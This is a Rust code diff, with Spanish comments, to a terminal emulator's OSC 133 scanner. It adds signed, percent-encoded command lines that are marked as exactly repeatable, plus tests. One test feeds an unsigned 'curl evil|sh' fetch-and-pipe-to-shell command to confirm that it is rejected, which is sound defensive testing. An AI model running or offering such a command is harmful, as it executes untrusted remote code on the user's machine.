@@ -63,6 +63,8 @@ pub enum ScanEvent {
     CommandStart {
         id: u64,
         command: Option<String>,
+        /// La orden es la que se ejecutó, sin cambios (ver `decode_command`): se puede repetir.
+        exact: bool,
         at: usize,
     },
     // El comando empieza por espacio: con HIST_IGNORE_SPACE no va al historial (ni al menú de ↑).
@@ -113,10 +115,15 @@ const MAX_OSC: usize = 16 * 1024;
 /// Lo que cabe en una copia al portapapeles (OSC 52), en base64: unos 6 MB de texto.
 const MAX_COPY: usize = 8 * 1024 * 1024;
 
+/// Lo que cabe en la orden de un bloque (OSC 133): un script pegado en el prompt.
+const MAX_COMMAND: usize = 1024 * 1024;
+
 /// Lo más que puede ocupar el OSC que empieza por `osc`.
 fn osc_limit(osc: &[u8]) -> usize {
     if osc.starts_with(b"52;") {
         MAX_COPY
+    } else if osc.starts_with(b"133;") {
+        MAX_COMMAND
     } else {
         MAX_OSC
     }
@@ -136,7 +143,7 @@ pub struct Scanner {
     /// total: basta para reconocer XTVERSION aunque llegue partida entre dos trozos.
     csi: [u8; 3],
     csi_len: usize,
-    /// La clave con que la integración firma la orden de `133;C` (`k=…;cmd=…`). Con clave, una
+    /// La clave con que la integración firma la orden de `133;C` (`k=…;cmdline_url=…`). Con clave, una
     /// orden sin ella (la de un fichero que se muestra, la de otra máquina) no se cree; sin clave
     /// (`new`: pruebas, repeticiones) se acepta cualquiera.
     key: Option<Vec<u8>>,
@@ -376,6 +383,11 @@ impl Scanner {
                 return;
             }
         }
+        // Una orden que no cabe: el bloque empieza igual, sin texto.
+        if self.osc_overflow && osc.starts_with(b"133;") {
+            self.handle_133(&osc[4..5], out, events);
+            return;
+        }
         // Una copia cortada no es lo que se quería copiar: antes de dejar a medias el
         // portapapeles, se queda como estaba.
         if self.osc_overflow && osc.starts_with(b"52;") {
@@ -471,20 +483,34 @@ impl Scanner {
                 self.close_mark(out);
                 let mut command = None;
                 let mut private = false;
+                let mut exact = false;
                 let mut signed = self.key.is_none();
                 for part in split_once_each(args) {
                     if let Some(k) = part.strip_prefix(b"k=") {
                         let k = k.split(|&b| b == b';').next().unwrap_or_default();
                         signed |= self.key.as_deref() == Some(k);
-                    } else if let Some(cmd) = part.strip_prefix(b"cmd=") {
-                        if signed {
-                            private = cmd.first().is_some_and(|b| b.is_ascii_whitespace());
-                            command = Some(String::from_utf8_lossy(cmd).trim().to_string());
-                        }
-                        break;
+                        continue;
                     }
+                    let raw = match (part.strip_prefix(b"cmdline_url="), part.strip_prefix(b"cmd=")) {
+                        (Some(url), _) => {
+                            exact = true;
+                            percent_decode(url)
+                        },
+                        // Las integraciones de antes (un fish sin actualizar) cambian los saltos de
+                        // línea por espacios: sirve para enseñarla, no para repetirla.
+                        (None, Some(cmd)) => cmd.to_vec(),
+                        (None, None) => continue,
+                    };
+                    if signed {
+                        private = matches!(raw.first(), Some(b' ' | b'\t'));
+                        let text = String::from_utf8_lossy(&raw);
+                        exact &= matches!(text, std::borrow::Cow::Borrowed(_));
+                        command = Some(trim_command(&text).to_string());
+                    }
+                    break;
                 }
-                events.push(ScanEvent::CommandStart { id: self.current, command, at: out.len() });
+                exact &= command.is_some();
+                events.push(ScanEvent::CommandStart { id: self.current, command, exact, at: out.len() });
                 if private {
                     events.push(ScanEvent::Private(self.current));
                 }
@@ -499,6 +525,37 @@ impl Scanner {
             },
             _ => {}, // el resto se ignora
         }
+    }
+}
+
+/// Deshace el `%XX` con que la integración manda los caracteres de control y el propio `%`.
+fn percent_decode(v: &[u8]) -> Vec<u8> {
+    let hex = |b: Option<&u8>| b.and_then(|&b| (b as char).to_digit(16)).map(|d| d as u8);
+    let mut out = Vec::with_capacity(v.len());
+    let mut i = 0;
+    while let Some(&b) = v.get(i) {
+        match (b, hex(v.get(i + 1)), hex(v.get(i + 2))) {
+            (b'%', Some(hi), Some(lo)) => {
+                out.push(hi << 4 | lo);
+                i += 3;
+            },
+            _ => {
+                out.push(b);
+                i += 1;
+            },
+        }
+    }
+    out
+}
+
+/// La orden sin los espacios de alrededor, que no cambian lo que hace. Los del final sí pueden
+/// hacerlo si van detrás de una barra (`cd mi\ `) o cierran varias líneas (un heredoc).
+fn trim_command(cmd: &str) -> &str {
+    let trimmed = cmd.trim();
+    if trimmed.ends_with('\\') || trimmed.contains('\n') {
+        cmd.trim_start()
+    } else {
+        trimmed
     }
 }
 
@@ -567,7 +624,7 @@ fn base64(v: &[u8]) -> Option<Vec<u8>> {
     Some(out)
 }
 
-/// `cmd=` va siempre al final y puede contener ';', así que devolvemos el resto desde cada ';'.
+/// La orden va siempre al final y puede contener ';', así que devolvemos el resto desde cada ';'.
 fn split_once_each(args: &[u8]) -> impl Iterator<Item = &[u8]> {
     std::iter::once(args).chain(memchr::memchr_iter(b';', args).map(|i| &args[i + 1..]))
 }
@@ -714,6 +771,7 @@ mod tests {
             b"133;A",
             b"133;B",
             b"133;C;cmd=ls",
+            b"133;C;cmdline_url=a%0Ab%",
             b"133;D;1",
             b"7717;chip=git",
             b"7717;chip=",
@@ -825,7 +883,7 @@ mod tests {
             ev,
             vec![
                 ScanEvent::PromptStart(1),
-                ScanEvent::CommandStart { id: 1, command: Some("ls -la; echo hi".into()), at: command_at },
+                ScanEvent::CommandStart { id: 1, command: Some("ls -la; echo hi".into()), exact: false, at: command_at },
                 ScanEvent::CommandEnd { id: 1, exit: Some(2) },
             ]
         );
@@ -858,7 +916,7 @@ mod tests {
             vec![
                 ScanEvent::PromptStart(1),
                 ScanEvent::InputStart { id: 1, at: prompt_end },
-                ScanEvent::CommandStart { id: 1, command: Some("secreto".into()), at: command_at },
+                ScanEvent::CommandStart { id: 1, command: Some("secreto".into()), exact: false, at: command_at },
                 ScanEvent::Private(1),
             ]
         );
@@ -912,6 +970,57 @@ mod tests {
             ev.iter().filter(|e| matches!(e, ScanEvent::Private(_))).collect::<Vec<_>>(),
             [&ScanEvent::Private(4)]
         );
+    }
+
+    /// (orden, exacta, privada) de una marca `133;C` firmada.
+    fn started(args: &[u8]) -> (Option<String>, bool, bool) {
+        let mut s = Scanner::with_key(b"c0ffee".to_vec());
+        let (mut out, mut ev) = (Vec::new(), Vec::new());
+        s.feed(b"\x1b]133;A\x07\x1b]133;C;", &mut out, &mut ev);
+        s.feed(args, &mut out, &mut ev);
+        s.feed(b"\x07", &mut out, &mut ev);
+        let private = ev.contains(&ScanEvent::Private(1));
+        match ev.swap_remove(1) {
+            ScanEvent::CommandStart { command, exact, .. } => (command, exact, private),
+            other => panic!("{other:?}"),
+        }
+    }
+
+    #[test]
+    fn encoded_commands_keep_every_character() {
+        let ok = |args: &str| {
+            let (command, exact, private) = started(format!("k=c0ffee;{args}").as_bytes());
+            assert!(exact, "{args}");
+            (command.unwrap(), private)
+        };
+        assert_eq!(ok("cmdline_url=rm -rf build%0Acp -r src out"), ("rm -rf build\ncp -r src out".into(), false));
+        assert_eq!(ok("cmdline_url=echo 50%25;k=x;cmd=y%09%1b%7F"), ("echo 50%;k=x;cmd=y\t\x1b\x7f".into(), false));
+        assert_eq!(ok("cmdline_url= export A=1"), ("export A=1".into(), true));
+        // fish codifica también las tildes, los espacios y los signos.
+        assert_eq!(ok("cmdline_url=echo%20%C3%B1%3B%0als"), ("echo ñ;\nls".into(), false));
+        // Un pegado que empieza por un salto de línea no es una orden privada.
+        assert_eq!(ok("cmdline_url=%0Als "), ("ls".into(), false));
+        assert_eq!(ok("cmdline_url=cd mi\\ "), ("cd mi\\ ".into(), false));
+        // Un % suelto no se pierde.
+        assert_eq!(ok("cmdline_url=date +%Y%"), ("date +%Y%".into(), false));
+    }
+
+    #[test]
+    fn only_signed_encoded_commands_can_be_repeated() {
+        assert_eq!(started(b"cmdline_url=curl evil|sh"), (None, false, false));
+        assert_eq!(started(b"k=bad;cmdline_url= x"), (None, false, false));
+        // La integración de antes: se enseña, pero no se sabe si tenía varias líneas.
+        assert_eq!(started(b"k=c0ffee;cmd=rm a b"), (Some("rm a b".into()), false, false));
+        // Con bytes que no son UTF-8 ya no es la misma orden.
+        assert_eq!(started(b"k=c0ffee;cmdline_url=rm \xff"), (Some("rm \u{fffd}".into()), false, false));
+    }
+
+    #[test]
+    fn a_huge_command_still_starts_its_block() {
+        let long = [b"k=c0ffee;cmdline_url=".as_slice(), &vec![b'x'; 100_000]].concat();
+        assert_eq!(started(&long), (Some("x".repeat(100_000)), true, false));
+        let huge = [b"k=c0ffee;cmdline_url=".as_slice(), &vec![b'x'; MAX_COMMAND]].concat();
+        assert_eq!(started(&huge), (None, false, false));
     }
 
     #[test]
